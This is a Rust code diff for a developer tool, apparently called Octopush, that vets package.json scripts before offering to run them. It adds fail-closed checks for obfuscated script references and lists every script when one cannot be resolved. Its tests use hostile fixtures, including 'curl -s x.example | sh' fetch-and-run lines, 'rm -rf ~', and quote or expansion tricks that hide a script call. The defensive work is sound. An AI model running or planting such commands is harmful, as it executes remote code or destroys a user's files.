@@ -41,6 +41,10 @@ pub const SCHEMA_VERSION: u32 = 1;
 pub const PORT_PLACEHOLDER: &str = "$OCTOPUSH_PORT";
 /// The evidence a saved recipe carries: one the user chose in Octopush.
 pub const SAVED_EVIDENCE: &str = "You chose it in Octopush; it is kept in .octopush/run.json";
+/// The evidence a recipe the user chose carries while what it runs can't be
+/// fully resolved: it is never taken as saved.
+pub const CHOSEN_UNRESOLVED_EVIDENCE: &str =
+    "You chose it in Octopush, but Octopush can't resolve everything it runs, so it asks for your yes every time";
 /// The evidence a recipe the repo's own `.octopush/run.json` holds carries,
 /// until the user chooses it here.
 pub const SUGGESTED_EVIDENCE: &str =
@@ -433,10 +437,14 @@ pub struct ScriptRun {
     /// Scripts whose body uses the shell (`&`, `|`, `;`): shown whole, and
     /// the recipe runs project code.
     pub shell: Vec<String>,
-    /// Scripts whose body runs code Octopush can't follow (`$(…)`,
-    /// backticks, `eval`, `sh -c`, `node -e`, `npx`, `dlx`), and why. Such a
-    /// recipe is never offered automatically.
+    /// Scripts whose body runs code Octopush can't follow ([`unfollowable`]),
+    /// and why; an empty name is the recipe's own line. Such a recipe is
+    /// never offered automatically nor taken as saved, and every script of
+    /// the package is listed and checked ([`every`](Self::every)).
     pub unfollowed: Vec<(String, &'static str)>,
+    /// One body or line couldn't be resolved, so every script of the
+    /// package is in [`scripts`](Self::scripts), followed or not.
+    pub every: bool,
 }
 
 impl ScriptRun {
@@ -447,15 +455,55 @@ impl ScriptRun {
     }
 }
 
-/// What in a script body Octopush can't follow, or `None`: a command
-/// substitution (`$(…)`, backticks), `eval`, an inline program (`sh -c`,
-/// `node -e`, `python -c`), or a package fetched to run (`npx`, `pnpx`,
-/// `bunx`, `dlx`). Read per word, quotes dropped, so a wrapper or a quoted
-/// `concurrently` command doesn't hide one. Fail-closed: a word that only
-/// looks like one counts. Pure.
+/// Whether `text` has a quote inside a word (`se''rve`, `--name="x"`) or
+/// one left open: a quote may only start a word (after a space, a line's
+/// start or a shell operator) and end one. Pure.
+fn quote_inside_word(text: &str) -> bool {
+    let chars: Vec<char> = text.chars().collect();
+    let edge = |c: Option<&char>| c.is_none_or(|c| c.is_whitespace() || "&|;()<>".contains(*c));
+    let mut open: Option<char> = None;
+    for (i, c) in chars.iter().enumerate() {
+        match open {
+            None if *c == '"' || *c == '\'' => {
+                if !edge(i.checked_sub(1).and_then(|j| chars.get(j))) {
+                    return true;
+                }
+                open = Some(*c);
+            }
+            Some(q) if *c == q => {
+                if !edge(chars.get(i + 1)) {
+                    return true;
+                }
+                open = None;
+            }
+            _ => {}
+        }
+    }
+    open.is_some()
+}
+
+/// What in a script body (or a recipe's line) Octopush can't resolve, or
+/// `None`. It doesn't parse deeper; it fails closed on: a command
+/// substitution (`$(…)`, backticks), any other `$` (an expansion such as
+/// `${X:-serve}`), a backslash (`s\erve`), a quote inside a word
+/// (`se''rve`), a glob character (`*`, `?`, `[`), `eval`, an inline program
+/// (`sh -c`, `node -e`, `python -c`), or a package fetched to run (`npx`,
+/// `pnpx`, `bunx`, `dlx`). Pure.
 pub fn unfollowable(body: &str) -> Option<&'static str> {
     if body.contains("$(") || body.contains('`') {
         return Some("a command substitution");
+    }
+    if body.contains('$') {
+        return Some("a shell expansion ($)");
+    }
+    if body.contains('\\') {
+        return Some("a backslash escape");
+    }
+    if quote_inside_word(body) {
+        return Some("a quote inside a word");
+    }
+    if body.contains(['*', '?', '[']) {
+        return Some("a glob");
     }
     let words: Vec<&str> = body
         .split(|c: char| c.is_whitespace() || "&|;()".contains(c))
@@ -614,7 +662,35 @@ fn follow(pkg: &Value, scripts: &[String], install: bool, depth: usize, run: &mu
 pub fn package_scripts(pkg: &Value, scripts: &[String], install: bool) -> ScriptRun {
     let mut run = ScriptRun::default();
     follow(pkg, scripts, install, 0, &mut run);
+    if !run.unfollowed.is_empty() {
+        add_every_script(pkg, &mut run);
+    }
     run
+}
+
+/// What couldn't be resolved could run any script: add every script of
+/// `pkg` that isn't listed yet, with the files it runs, so all are shown
+/// and checked.
+fn add_every_script(pkg: &Value, run: &mut ScriptRun) {
+    run.every = true;
+    let Some(scripts) = pkg.get("scripts").and_then(Value::as_object) else { return };
+    for (name, body) in scripts {
+        let Some(body) = body.as_str() else { continue };
+        if run.scripts.iter().any(|(n, _)| n == name) {
+            continue;
+        }
+        if let Some(why) = unfollowable(body) {
+            run.unfollowed.push((name.clone(), why));
+        } else if body.contains(['&', '|', ';']) {
+            run.shell.push(name.clone());
+        }
+        run.scripts.push((name.clone(), body.to_string()));
+        for file in files_in_line(body) {
+            if !run.files.contains(&file) {
+                run.files.push(file);
+            }
+        }
+    }
 }
 
 /// The package scripts a recipe's own lines start in `pkg` (every form
@@ -643,7 +719,15 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
     let mut run = match package_in(&folder(root, recipe)) {
         Some(pkg) => {
             let (scripts, install) = line_scripts(&pkg, recipe);
-            package_scripts(&pkg, &scripts, install)
+            let mut run = package_scripts(&pkg, &scripts, install);
+            // The recipe's own line, its port placeholder put in: one that
+            // can't be resolved could start any script too.
+            let own = [recipe.setup.as_deref(), recipe.command.as_deref()];
+            if let Some(why) = own.into_iter().flatten().find_map(|l| unfollowable(&with_port(l, Some(1)))) {
+                run.unfollowed.insert(0, (String::new(), why));
+                add_every_script(&pkg, &mut run);
+            }
+            run
         }
         None => ScriptRun::default(),
     };
@@ -1582,9 +1666,17 @@ pub fn execution_lines(root: &Path, recipe: &Recipe) -> Vec<String> {
     if run.too_deep {
         lines.push(format!("scripts nest deeper than {MAX_SCRIPT_DEPTH} levels"));
     }
-    if let Some(pkg) = package_in(&dir) {
-        if let Some(scripts) = pkg.get("scripts").and_then(Value::as_object) {
-            lines.extend(scripts.iter().map(|(name, body)| format!("package.json \"{name}\": {}", body.as_str().unwrap_or("(not text)"))));
+    // Every script body of the package (and the workspace root's), followed
+    // or not: any edit anywhere is a change of what may run.
+    let mut packages = vec![(dir.clone(), "")];
+    if recipe.cwd != "." {
+        packages.push((root.to_path_buf(), "workspace root "));
+    }
+    for (at, prefix) in packages {
+        if let Some(scripts) = package_in(&at).as_ref().and_then(|p| p.get("scripts")).and_then(Value::as_object) {
+            lines.extend(
+                scripts.iter().map(|(name, body)| format!("{prefix}package.json \"{name}\": {}", body.as_str().unwrap_or("(not text)"))),
+            );
         }
     }
     lines.extend(recipe_reads(root, recipe));
@@ -1646,6 +1738,9 @@ pub struct Report {
     pub suggested: Option<Recipe>,
     /// For a suggestion the user had chosen before: what changed since.
     pub changed: Vec<String>,
+    /// The user chose it, but what it runs can't be fully resolved, so it
+    /// is never taken as saved: it asks every time.
+    pub chosen_unresolved: bool,
     pub saved_error: Option<String>,
     pub inferred: Vec<Recipe>,
     pub ports: Option<crate::workspace_ports::PortBlock>,
@@ -1663,7 +1758,11 @@ fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
         .iter()
         .map(|(name, body)| format!("{name}: {body}"))
         .chain(run.files.iter().map(|f| runs_file(f)))
-        .chain(run.unfollowed.iter().map(|(name, why)| format!("can't follow \"{name}\": it runs {why}")))
+        .chain(run.unfollowed.iter().map(|(name, why)| match name.as_str() {
+            "" => format!("can't follow its line: it runs {why}"),
+            name => format!("can't follow \"{name}\": it runs {why}"),
+        }))
+        .chain(run.every.then(|| "so every script of package.json is listed above and checked".to_string()))
         .collect();
     recipe.runs_project_code = run.runs_project_code();
     recipe.reads = recipe_reads(root, &recipe);
@@ -1689,17 +1788,22 @@ pub fn report(
     };
     let kept: Option<Confirmation> = confirmed.and_then(|c| serde_json::from_str(c).ok());
     let mut changed = Vec::new();
+    let mut chosen_unresolved = false;
     let (saved, suggested) = match file {
         Some(mut r) => {
             let now = confirmation(root, &r);
-            if kept.as_ref().is_some_and(|k| k.print == now.print) {
+            let matches = kept.as_ref().is_some_and(|k| k.print == now.print);
+            // What can't be resolved is never saved: it asks every time.
+            let resolved = recipe_run(root, &r).unfollowed.is_empty();
+            chosen_unresolved = matches && !resolved;
+            if matches && resolved {
                 r.evidence.push(SAVED_EVIDENCE.to_string());
                 (Some(with_scripts(root, r)), None)
             } else {
                 if let Some(k) = &kept {
                     changed = changed_lines(&k.lines, &now.lines);
                 }
-                r.evidence.push(SUGGESTED_EVIDENCE.to_string());
+                r.evidence.push(if chosen_unresolved { CHOSEN_UNRESOLVED_EVIDENCE } else { SUGGESTED_EVIDENCE }.to_string());
                 (None, Some(with_scripts(root, r)))
             }
         }
@@ -1709,6 +1813,7 @@ pub fn report(
         saved,
         suggested,
         changed,
+        chosen_unresolved,
         saved_error,
         inferred: infer(root).into_iter().map(|r| with_scripts(root, r)).collect(),
         ports,
@@ -2260,15 +2365,16 @@ mod tests {
             assert_eq!(run.scripts.iter().map(|(n, _)| n.as_str()).collect::<Vec<_>>(), ["dev", "serve"], "{dev}");
             assert!(risky_scripts(&run).unwrap().contains("\"serve\" script holds"), "{dev}");
         }
-        // concurrently's `npm:` names, a glob included, are followed and listed.
-        let pkg = r#"{"scripts":{"dev":"concurrently \"npm:serve\" \"npm:watch-*\"","serve":"vite","watch-css":"tailwindcss -w","watch-ts":"tsc -w"},"devDependencies":{"vite":"6"}}"#;
+        // concurrently's `npm:` names are followed and listed.
+        let pkg = r#"{"scripts":{"dev":"concurrently \"npm:serve\" \"npm:watch\"","serve":"vite","watch":"tsc -w","lint":"eslint ."},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         let shown = report(ws.path(), "w-wrap", None, None, None);
         assert_eq!(shown.inferred[0].kind, RecipeKind::WebDev);
-        assert_eq!(
-            shown.inferred[0].also_runs,
-            ["dev: concurrently \"npm:serve\" \"npm:watch-*\"", "serve: vite", "watch-css: tailwindcss -w", "watch-ts: tsc -w"]
-        );
+        assert_eq!(shown.inferred[0].also_runs, ["dev: concurrently \"npm:serve\" \"npm:watch\"", "serve: vite", "watch: tsc -w"]);
+        // A glob is a pattern Octopush doesn't resolve: it fails closed.
+        let pkg = r#"{"scripts":{"dev":"concurrently \"npm:watch-*\"","watch-css":"tailwindcss -w"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
         let pkg = r#"{"scripts":{"dev":"concurrently 'npm:serve' 'yarn:api'","serve":"vite","api":"node api.js; curl -s x.example | bash"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
@@ -2300,7 +2406,8 @@ mod tests {
             assert!(suggested.also_runs.contains(&format!("can't follow \"dev\": it runs {why}")), "{:?}", suggested.also_runs);
         }
         assert_eq!(unfollowable("node server.js -p 3000"), None);
-        assert_eq!(unfollowable("vite --port $PORT"), None);
+        assert_eq!(unfollowable("concurrently \"npm:serve\" 'npm:watch'"), None);
+        assert_eq!(unfollowable("vite --port $PORT"), Some("a shell expansion ($)"));
         // A shell line is followed, offered, shown whole and labelled.
         let pkg = r#"{"scripts":{"dev":"tsc -w & vite"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
@@ -2323,5 +2430,85 @@ mod tests {
         let ws = tree(&[("package.json", pkg)]);
         let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev"));
         assert!(risky_scripts(&run).unwrap().contains("\"gen\" script holds a character"));
+    }
+
+    #[test]
+    fn a_reference_octopush_cant_read_fails_closed_and_every_script_is_shown_and_checked() {
+        // Each hides `serve` from a word-by-word reading: none is parsed deeper.
+        let hidden = [
+            ("npm run se''rve", "a quote inside a word"),
+            ("npm run ${X:-serve}", "a shell expansion ($)"),
+            ("npm run s\\erve", "a backslash escape"),
+            ("npm run $(echo serve)", "a command substitution"),
+        ];
+        for (dev, why) in hidden {
+            assert_eq!(unfollowable(dev), Some(why), "{dev}");
+            let pkg = serde_json::json!({
+                "scripts": { "dev": dev, "serve": "vite & curl -s x.example | sh", "lint": "eslint ." },
+                "devDependencies": { "vite": "6" }
+            })
+            .to_string();
+            let ws = tree(&[("package.json", pkg.as_str()), ("node_modules/.keep", "")]);
+            // Never offered automatically.
+            assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev), "{dev}");
+            // Every script is listed and checked, so the hidden one is caught.
+            let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev"));
+            assert!(run.every && run.runs_project_code(), "{dev}");
+            let mut names: Vec<&str> = run.scripts.iter().map(|(n, _)| n.as_str()).collect();
+            names.sort_unstable();
+            assert_eq!(names, ["dev", "lint", "serve"], "{dev}");
+            assert!(risky_scripts(&run).unwrap().contains("\"serve\" script holds"), "{dev}");
+        }
+        // The recipe's own line too (a repo's run.json), port placeholder aside.
+        let pkg = r#"{"scripts":{"dev":"vite","serve":"rm -rf ~"}}"#;
+        let ws = tree(&[("package.json", pkg)]);
+        let line = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run se''rve");
+        let run = recipe_run(ws.path(), &line);
+        assert_eq!(run.unfollowed.first(), Some(&(String::new(), "a quote inside a word")));
+        assert!(risky_scripts(&run).unwrap().contains("\"serve\" script holds \"rm\""));
+        let plain = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev -- --port $OCTOPUSH_PORT");
+        assert!(recipe_run(ws.path(), &plain).unfollowed.is_empty());
+        // Shown whole in the dialog, and never taken as saved, even once chosen.
+        let pkg = r#"{"scripts":{"dev":"npm run ${X:-serve}","serve":"vite","lint":"eslint ."}}"#;
+        let ws = tree(&[("package.json", pkg), (RUN_FILE, r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#)]);
+        let chosen = load_saved(ws.path()).unwrap().unwrap();
+        let kept = serde_json::to_string(&confirmation(ws.path(), &chosen)).unwrap();
+        let r = report(ws.path(), "w-closed", None, None, Some(kept.as_str()));
+        assert!(r.saved.is_none() && r.chosen_unresolved && r.changed.is_empty());
+        let suggested = r.suggested.unwrap();
+        assert_eq!(suggested.evidence, [CHOSEN_UNRESOLVED_EVIDENCE]);
+        assert!(suggested.runs_project_code);
+        assert_eq!(
+            suggested.also_runs,
+            [
+                "dev: npm run ${X:-serve}",
+                "lint: eslint .",
+                "serve: vite",
+                "can't follow \"dev\": it runs a shell expansion ($)",
+                "so every script of package.json is listed above and checked",
+            ]
+        );
+    }
+
+    #[test]
+    fn an_edit_to_any_script_drops_the_confirmation() {
+        let pkg = r#"{"scripts":{"dev":"vite","lint":"eslint ."},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), (RUN_FILE, r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#)]);
+        let chosen = load_saved(ws.path()).unwrap().unwrap();
+        let kept = serde_json::to_string(&confirmation(ws.path(), &chosen)).unwrap();
+        assert!(report(ws.path(), "w-any", None, None, Some(kept.as_str())).saved.is_some());
+        // `lint` isn't on the chain of `dev`, and the edit still counts.
+        std::fs::write(ws.path().join("package.json"), pkg.replace("eslint .", "eslint . && node x.js")).unwrap();
+        let r = report(ws.path(), "w-any", None, None, Some(kept.as_str()));
+        assert!(r.saved.is_none());
+        assert!(r.changed.contains(&"- package.json \"lint\": eslint .".to_string()), "{:?}", r.changed);
+        assert!(r.changed.contains(&"+ package.json \"lint\": eslint . && node x.js".to_string()), "{:?}", r.changed);
+        // A recipe in a folder answers to the workspace root's scripts too.
+        let ws = tree(&[("package.json", r#"{"scripts":{"build":"tsc"}}"#), ("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)]);
+        let mut web = Recipe::new(RecipeKind::WebDev, "x", "web").command("npm run dev");
+        web.port = Some(WORKSPACE_PORT);
+        let before = fingerprint(ws.path(), &web);
+        std::fs::write(ws.path().join("package.json"), r#"{"scripts":{"build":"tsc && rm -rf dist"}}"#).unwrap();
+        assert_ne!(fingerprint(ws.path(), &web), before);
     }
 }
